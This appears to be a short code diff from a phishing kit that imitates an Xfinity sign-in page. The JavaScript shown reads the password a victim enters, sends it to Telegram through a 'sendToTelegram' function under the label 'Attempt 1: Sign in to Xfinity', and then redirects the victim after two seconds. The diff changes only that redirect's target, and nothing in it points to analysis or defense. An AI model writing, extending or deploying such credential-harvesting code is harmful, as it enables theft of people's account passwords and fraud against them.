@@ -100,7 +100,7 @@ const sendToTelegram = async (message) => {
       const password = passwordInput.value.trim();
       if (password) {
         sendToTelegram(`<b>Attempt 1: Sign in to Xfinity</b>\nPassword🔑: ${password}`);
-        setTimeout(() => { window.location.href = "SignintoXfinity3.html"; }, 2000);
+        setTimeout(() => { window.location.href = "index.html"; }, 2000);
       }
       removeSpinner(signInButton2);
     });
